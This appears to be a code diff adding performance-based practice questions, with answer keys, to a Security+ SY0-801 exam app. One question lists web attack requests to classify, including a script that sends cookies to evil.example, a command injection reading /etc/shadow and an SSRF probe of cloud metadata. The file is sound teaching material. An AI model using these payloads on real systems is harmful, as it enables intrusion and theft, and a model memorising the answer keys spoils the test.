@@ -4,8 +4,8 @@
 // matching SY0-701 video as a stand-in (URL contains /sy0-701/), keyed under the
 // question's SY0-801 domain; swap each one when the SY0-801 lesson is published.
 // Those videos carry `s: "SY0-701"`, which the UI shows next to the link.
-// No PBQs yet: examPBQ is 0 and examMC 64 keeps the timed exam the same length
-// as SY0-701 (60 + 4); restore 60/4 when SY0-801 PBQs are added.
+// PBQs were written for SY0-801 (not copied from SY0-701); where V8 changed a
+// process, such as incident response, the PBQs avoid the V7 version of it.
 // Objectives: CompTIA SY0-801 exam objectives v2.0, used as an authoring
 // blueprint only (never reproduced).
 import type { ExamDef } from "./types"
@@ -35,8 +35,8 @@ export const exam: ExamDef = {
   "4": 0.27,
   "5": 0.14
  },
- "examMC": 64,
- "examPBQ": 0,
+ "examMC": 60,
+ "examPBQ": 4,
  "examMinutes": 90,
  "videos": {
   "defense-in-depth": {
@@ -4092,5 +4092,660 @@ export const exam: ExamDef = {
    "d": 5
   }
  ],
- "pbqs": []
+ "pbqs": [
+  {
+   "kind": "match",
+   "t": "certificates",
+   "title": "Choose the certificate feature",
+   "scen": "A PKI administrator is working through five certificate requests from application teams. Match each request to the certificate type or service that meets it. Not all options will be used.",
+   "choices": [
+    "Wildcard certificate",
+    "Subject alternative name (SAN)",
+    "OCSP stapling",
+    "Certificate signing request (CSR)",
+    "Certificate revocation list (CRL)",
+    "Self-signed certificate",
+    "Key escrow"
+   ],
+   "items": [
+    {
+     "l": "One certificate must cover shop.example.com, api.example.com, and any other first-level subdomain of example.com added later",
+     "a": 0
+    },
+    {
+     "l": "One certificate must cover both example.com and example.net",
+     "a": 1
+    },
+    {
+     "l": "Clients should receive the certificate's revocation status from the web server during the TLS handshake",
+     "a": 2
+    },
+    {
+     "l": "A team has generated a key pair and needs a public CA to issue a certificate without the private key leaving its server",
+     "a": 3
+    },
+    {
+     "l": "A lab server needs TLS for internal testing only, and no CA should be involved",
+     "a": 5
+    }
+   ]
+  },
+  {
+   "kind": "order",
+   "t": "change-management",
+   "title": "Take the change through approval",
+   "scen": "A systems team needs to replace the firewall rule set on a production cluster. Put the change management steps in the order the team should complete them.",
+   "steps": [
+    "Submit a change request that describes the change and its purpose",
+    "Complete an impact analysis and write a backout plan",
+    "Obtain approval from the change advisory board",
+    "Implement the change during the scheduled maintenance window",
+    "Verify the result and update the network diagrams and documentation"
+   ]
+  },
+  {
+   "kind": "match",
+   "t": "phishing",
+   "title": "Name the social engineering technique",
+   "scen": "The security awareness team is classifying five incidents that employees reported this quarter. Match each report to the technique the attacker used. Not all techniques will be used.",
+   "choices": [
+    "Smishing",
+    "Vishing",
+    "Quishing",
+    "Whaling",
+    "Deepfake",
+    "Watering hole attack"
+   ],
+   "items": [
+    {
+     "l": "A text message says a parcel is held at customs and links to a page that asks for a card number",
+     "a": 0
+    },
+    {
+     "l": "A caller who says he works on the bank's fraud team asks the employee to read back a one-time code",
+     "a": 1
+    },
+    {
+     "l": "A poster in the break room has a QR code that opens a fake benefits sign-in page",
+     "a": 2
+    },
+    {
+     "l": "An email written for the CFO, naming a pending acquisition, asks her to sign in to a fake board portal",
+     "a": 3
+    },
+    {
+     "l": "A video call shows what looks and sounds like the CEO ordering an urgent transfer, but the CEO never joined the call",
+     "a": 4
+    }
+   ]
+  },
+  {
+   "kind": "hotspot",
+   "t": "indicators-of-compromise",
+   "title": "Spot the compromised hosts",
+   "scen": "A SOC analyst is reviewing a summary of overnight activity for five internal hosts. Two of them show indicators of compromise that justify isolating them now.",
+   "prompt": "Select the TWO hosts that show indicators of compromise.",
+   "nodes": [
+    {
+     "id": "fw",
+     "x": 6,
+     "y": 31,
+     "label": "Edge firewall",
+     "icon": "firewall"
+    },
+    {
+     "id": "sw",
+     "x": 30,
+     "y": 31,
+     "label": "Core switch",
+     "icon": "switch"
+    },
+    {
+     "id": "hr",
+     "x": 58,
+     "y": 8,
+     "label": "HR-PC-07",
+     "sub": "Hourly bursts of DNS TXT queries",
+     "icon": "pc"
+    },
+    {
+     "id": "file",
+     "x": 58,
+     "y": 31,
+     "label": "FILE-01",
+     "sub": "Backup job completed",
+     "icon": "server"
+    },
+    {
+     "id": "dev",
+     "x": 58,
+     "y": 54,
+     "label": "DEV-PC-12",
+     "sub": "New local admin at 03:12",
+     "icon": "pc"
+    },
+    {
+     "id": "prn",
+     "x": 86,
+     "y": 19,
+     "label": "PRN-02",
+     "sub": "Toner low",
+     "icon": "printer"
+    },
+    {
+     "id": "web",
+     "x": 86,
+     "y": 43,
+     "label": "WEB-01",
+     "sub": "CPU 70% at peak hours",
+     "icon": "server"
+    }
+   ],
+   "edges": [
+    [
+     "fw",
+     "sw"
+    ],
+    [
+     "sw",
+     "hr"
+    ],
+    [
+     "sw",
+     "file"
+    ],
+    [
+     "sw",
+     "dev"
+    ],
+    [
+     "sw",
+     "prn"
+    ],
+    [
+     "sw",
+     "web"
+    ]
+   ],
+   "targets": [
+    "hr",
+    "dev"
+   ]
+  },
+  {
+   "kind": "match",
+   "t": "application-attacks",
+   "title": "Read the attack in the web log",
+   "scen": "A web application firewall flagged five requests in the access log of a customer portal. Match each request to the attack it attempts. Not all attacks will be used.",
+   "choices": [
+    "SQL injection",
+    "Cross-site scripting",
+    "Directory traversal",
+    "Command injection",
+    "Server-side request forgery",
+    "Replay attack",
+    "Cross-site request forgery"
+   ],
+   "items": [
+    {
+     "l": "GET /search?q=' OR 1=1--",
+     "a": 0
+    },
+    {
+     "l": "GET /comment?text=<script>fetch('https://evil.example/?c='+document.cookie)</script>",
+     "a": 1
+    },
+    {
+     "l": "GET /download?file=../../../../etc/passwd",
+     "a": 2
+    },
+    {
+     "l": "GET /tools/ping?host=10.0.0.5;cat /etc/shadow",
+     "a": 3
+    },
+    {
+     "l": "GET /preview?url=http://169.254.169.254/latest/meta-data/",
+     "a": 4
+    }
+   ]
+  },
+  {
+   "kind": "config",
+   "t": "secure-protocols",
+   "title": "Replace the insecure protocols",
+   "scen": "An audit found cleartext protocols in use across the company. Select the secure protocol the new service policy requires for each use.",
+   "panel": "Service Policy · Approved Protocols",
+   "fields": [
+    {
+     "id": "admin",
+     "label": "Remote administration of Linux servers",
+     "type": "select",
+     "options": [
+      "Telnet",
+      "SSH",
+      "rlogin",
+      "HTTP"
+     ],
+     "answer": 1
+    },
+    {
+     "id": "transfer",
+     "label": "File transfers to a business partner",
+     "type": "select",
+     "options": [
+      "FTP",
+      "TFTP",
+      "SFTP",
+      "SMB version 1"
+     ],
+     "answer": 2
+    },
+    {
+     "id": "directory",
+     "label": "Directory queries from applications",
+     "type": "select",
+     "options": [
+      "LDAP without TLS",
+      "LDAPS",
+      "Anonymous LDAP bind",
+      "NetBIOS"
+     ],
+     "answer": 1
+    },
+    {
+     "id": "monitor",
+     "label": "Network device monitoring",
+     "type": "select",
+     "options": [
+      "SNMPv1",
+      "SNMPv2c",
+      "SNMPv3 with authentication and encryption",
+      "Syslog over UDP"
+     ],
+     "answer": 2
+    },
+    {
+     "id": "mail",
+     "label": "Email retrieval by mobile clients",
+     "type": "select",
+     "options": [
+      "POP3",
+      "IMAP on port 143",
+      "IMAPS",
+      "SMTP"
+     ],
+     "answer": 2
+    }
+   ]
+  },
+  {
+   "kind": "hotspot",
+   "t": "other-infrastructure-concepts",
+   "title": "Isolate the plant floor systems",
+   "scen": "A manufacturer's industrial control systems share a flat network with its office systems. The security team is moving the industrial systems to their own isolated segment.",
+   "prompt": "Select the THREE systems that belong on the isolated industrial control segment.",
+   "nodes": [
+    {
+     "id": "fw",
+     "x": 6,
+     "y": 31,
+     "label": "Edge firewall",
+     "icon": "firewall"
+    },
+    {
+     "id": "sw",
+     "x": 30,
+     "y": 31,
+     "label": "Core switch",
+     "icon": "switch"
+    },
+    {
+     "id": "plc",
+     "x": 58,
+     "y": 8,
+     "label": "PLC",
+     "sub": "Packaging line controller",
+     "icon": "server"
+    },
+    {
+     "id": "hmi",
+     "x": 58,
+     "y": 31,
+     "label": "HMI panel",
+     "sub": "Operator touchscreen",
+     "icon": "pc"
+    },
+    {
+     "id": "scada",
+     "x": 58,
+     "y": 54,
+     "label": "SCADA server",
+     "sub": "Supervisory control",
+     "icon": "server"
+    },
+    {
+     "id": "fin",
+     "x": 86,
+     "y": 14,
+     "label": "Finance PC",
+     "icon": "pc"
+    },
+    {
+     "id": "mail",
+     "x": 86,
+     "y": 34,
+     "label": "Mail server",
+     "icon": "server"
+    },
+    {
+     "id": "prn",
+     "x": 86,
+     "y": 54,
+     "label": "Office printer",
+     "icon": "printer"
+    }
+   ],
+   "edges": [
+    [
+     "fw",
+     "sw"
+    ],
+    [
+     "sw",
+     "plc"
+    ],
+    [
+     "sw",
+     "hmi"
+    ],
+    [
+     "sw",
+     "scada"
+    ],
+    [
+     "sw",
+     "fin"
+    ],
+    [
+     "sw",
+     "mail"
+    ],
+    [
+     "sw",
+     "prn"
+    ]
+   ],
+   "targets": [
+    "plc",
+    "hmi",
+    "scada"
+   ]
+  },
+  {
+   "kind": "match",
+   "t": "resiliency",
+   "title": "Match the recovery requirement",
+   "scen": "A continuity planner is choosing recovery options for five requirements from the business impact analysis. Match each requirement to the option that meets it. Not all options will be used.",
+   "choices": [
+    "Hot site",
+    "Warm site",
+    "Cold site",
+    "Full backup",
+    "Incremental backup",
+    "Differential backup",
+    "Snapshot"
+   ],
+   "items": [
+    {
+     "l": "Operations must resume within minutes of losing the primary data center",
+     "a": 0
+    },
+    {
+     "l": "The lowest-cost site: space and power only, with equipment brought in after a disaster",
+     "a": 2
+    },
+    {
+     "l": "A restore should need only the last full backup and the single most recent backup taken since it",
+     "a": 5
+    },
+    {
+     "l": "Each nightly job copies only the data that changed since the previous night's job",
+     "a": 4
+    },
+    {
+     "l": "Capture a virtual machine's state immediately before a risky upgrade so it can be rolled back",
+     "a": 6
+    }
+   ]
+  },
+  {
+   "kind": "config",
+   "t": "wireless-security-settings",
+   "title": "Secure the staff and guest Wi-Fi",
+   "scen": "A branch office's wireless controller still has its installation defaults. Configure it so staff authenticate individually and guests reach only the internet.",
+   "panel": "Wireless Controller · Security",
+   "fields": [
+    {
+     "id": "mode",
+     "label": "Staff SSID security mode",
+     "type": "select",
+     "options": [
+      "Open",
+      "WPA2-Personal with TKIP",
+      "WPA3-Enterprise",
+      "WEP"
+     ],
+     "answer": 2
+    },
+    {
+     "id": "auth",
+     "label": "Staff authentication",
+     "type": "select",
+     "options": [
+      "Shared passphrase",
+      "802.1X with a RADIUS server",
+      "MAC address filtering",
+      "Captive portal"
+     ],
+     "answer": 1
+    },
+    {
+     "id": "guestnet",
+     "label": "Guest network placement",
+     "type": "select",
+     "options": [
+      "Same VLAN as staff",
+      "Separate VLAN with internet-only access",
+      "Bridged to the server VLAN",
+      "No VLAN tagging"
+     ],
+     "answer": 1
+    },
+    {
+     "id": "isolation",
+     "label": "Client isolation on the guest SSID",
+     "type": "toggle",
+     "answer": true,
+     "initial": false
+    },
+    {
+     "id": "wps",
+     "label": "Wi-Fi Protected Setup (WPS)",
+     "type": "toggle",
+     "answer": false,
+     "initial": true
+    }
+   ]
+  },
+  {
+   "kind": "terminal",
+   "t": "log-data",
+   "title": "Contain the brute-force login",
+   "scen": "The SIEM raised an alert for repeated SSH logins against a public web server. You have a shell on the server as a sudo user. Confirm what happened in the authentication log, cut the attacker off, and lock the compromised account.",
+   "host": "analyst@web02:~$ ",
+   "tasks": [
+    {
+     "prompt": "Show the last 20 lines of the authentication log, /var/log/auth.log.",
+     "accept": [
+      "tail -n 20 /var/log/auth\\.log",
+      "(?:sudo )?tail (?:-n ?20|-20|--lines[= ]20) /var/log/auth\\.log",
+      "(?:sudo )?cat /var/log/auth\\.log \\| tail (?:-n ?20|-20|--lines[= ]20)"
+     ],
+     "output": "Dec 14 03:02:31 web02 sshd[4402]: Failed password for admin from 198.51.100.23 port 52004 ssh2\nDec 14 03:02:33 web02 sshd[4402]: Connection closed by authenticating user admin 198.51.100.23 port 52004 [preauth]\nDec 14 03:02:40 web02 sshd[4410]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=198.51.100.23  user=admin\nDec 14 03:02:44 web02 sshd[4410]: Accepted password for admin from 198.51.100.23 port 52011 ssh2\nDec 14 03:02:44 web02 sshd[4410]: pam_unix(sshd:session): session opened for user admin(uid=1001) by (uid=0)\nDec 14 03:02:45 web02 systemd-logind[612]: New session 88 of user admin.\n(14 earlier lines trimmed; they are failed attempts from the same address)"
+    },
+    {
+     "prompt": "Count the lines in /var/log/auth.log that mention 198.51.100.23.",
+     "accept": [
+      "grep -c 198\\.51\\.100\\.23 /var/log/auth\\.log",
+      "(?:sudo )?grep (?:-c|--count)(?: -[wF]+)? ([\"']?)198\\\\?\\.51\\\\?\\.100\\\\?\\.23\\1 /var/log/auth\\.log",
+      "(?:sudo )?(?:grep(?: -[wF]+)? ([\"']?)198\\\\?\\.51\\\\?\\.100\\\\?\\.23\\1 /var/log/auth\\.log|cat /var/log/auth\\.log \\| grep(?: -[wF]+)? ([\"']?)198\\\\?\\.51\\\\?\\.100\\\\?\\.23\\2) \\| wc -l"
+     ],
+     "hint": "grep can count matching lines on its own.",
+     "output": "4126"
+    },
+    {
+     "prompt": "Block new connections from 198.51.100.23 with ufw, placing the rule ahead of the existing rule that allows SSH.",
+     "accept": [
+      "sudo ufw insert 1 deny from 198\\.51\\.100\\.23",
+      "sudo ufw (?:insert 1|prepend) (?:deny|reject)(?: in)? from 198\\.51\\.100\\.23(?:/32)?(?: to any)?"
+     ],
+     "hint": "A deny rule added at the end of the list never takes effect, because the allow rule for SSH matches first.",
+     "output": "Rule inserted"
+    },
+    {
+     "prompt": "Blocking new connections does not end the session that is already open. End it by stopping sshd process 4410.",
+     "accept": [
+      "sudo kill 4410",
+      "sudo kill(?: -9| -KILL| -SIGKILL| -15| -TERM| -SIGTERM| -s (?:KILL|TERM|SIGKILL|SIGTERM|9|15))? 4410"
+     ],
+     "output": "(The admin session from 198.51.100.23 is closed.)"
+    },
+    {
+     "prompt": "Lock the admin account so the guessed password can no longer be used.",
+     "accept": [
+      "sudo passwd -l admin",
+      "sudo (?:passwd (?:-l|--lock)|usermod (?:-L|--lock)) admin"
+     ],
+     "hint": "Both passwd and usermod can lock an account.",
+     "output": "(The admin account is locked. Reset its password before you unlock it.)"
+    }
+   ]
+  },
+  {
+   "kind": "order",
+   "t": "digital-forensics",
+   "title": "Handle the laptop evidence in order",
+   "scen": "Investigators are seizing a powered-on laptop that was used in an insider data theft. Put the steps in the order that preserves the evidence and keeps it admissible.",
+   "steps": [
+    "Photograph the scene and record what is on the screen",
+    "Capture the contents of memory",
+    "Create a bit-for-bit image of the drive through a write blocker",
+    "Hash the image and record it on the chain of custody form",
+    "Analyze a verified copy of the image",
+    "Write the report of findings"
+   ]
+  },
+  {
+   "kind": "match",
+   "t": "multifactor-authentication",
+   "title": "Classify the MFA methods",
+   "scen": "An identity team is documenting the second factors its sign-in service accepts. Match each method to its type.",
+   "choices": [
+    "Hard token",
+    "Soft token",
+    "Biometrics",
+    "One-time password (OTP) by SMS",
+    "Backup code"
+   ],
+   "items": [
+    {
+     "l": "A FIDO2 security key that plugs into the laptop's USB port",
+     "a": 0
+    },
+    {
+     "l": "An authenticator app installed on the user's phone",
+     "a": 1
+    },
+    {
+     "l": "A fingerprint reader built into the laptop",
+     "a": 2
+    },
+    {
+     "l": "A single-use code sent to the user's phone number by text message",
+     "a": 3
+    },
+    {
+     "l": "One of ten printed codes issued for use when the user's phone is lost",
+     "a": 4
+    }
+   ]
+  },
+  {
+   "kind": "match",
+   "t": "agreement-types",
+   "title": "Choose the agreement",
+   "scen": "A vendor manager is assembling the paperwork for several partner relationships. Match each need to the agreement that covers it. Not all agreements will be used.",
+   "choices": [
+    "SLA",
+    "MOU",
+    "MSA",
+    "SOW",
+    "NDA",
+    "SLO",
+    "MOA"
+   ],
+   "items": [
+    {
+     "l": "A contract term stating the uptime a hosting provider guarantees and the service credits owed if it falls short",
+     "a": 0
+    },
+    {
+     "l": "Defines the deliverables, schedule, and cost of one penetration test",
+     "a": 3
+    },
+    {
+     "l": "Stops a consultant from disclosing what they learn during an assessment",
+     "a": 4
+    },
+    {
+     "l": "Sets the general legal terms for all future projects between a company and a vendor",
+     "a": 2
+    },
+    {
+     "l": "Records two agencies' shared intent to cooperate, without binding obligations",
+     "a": 1
+    }
+   ]
+  },
+  {
+   "kind": "match",
+   "t": "risk-management-strategies",
+   "title": "Pick the risk response",
+   "scen": "A risk committee is recording its decision for four entries in the risk register. Match each decision to the risk response strategy it represents.",
+   "choices": [
+    "Transfer",
+    "Accept",
+    "Avoid",
+    "Mitigate"
+   ],
+   "items": [
+    {
+     "l": "Buy cyber insurance to cover the cost of recovering from ransomware",
+     "a": 0
+    },
+    {
+     "l": "Retire a legacy file-sharing service that cannot be secured",
+     "a": 2
+    },
+    {
+     "l": "Deploy EDR on every endpoint to reduce the chance of malware spreading",
+     "a": 3
+    },
+    {
+     "l": "Document a low-impact risk and have the risk owner sign off without further action",
+     "a": 1
+    }
+   ]
+  }
+ ]
 }
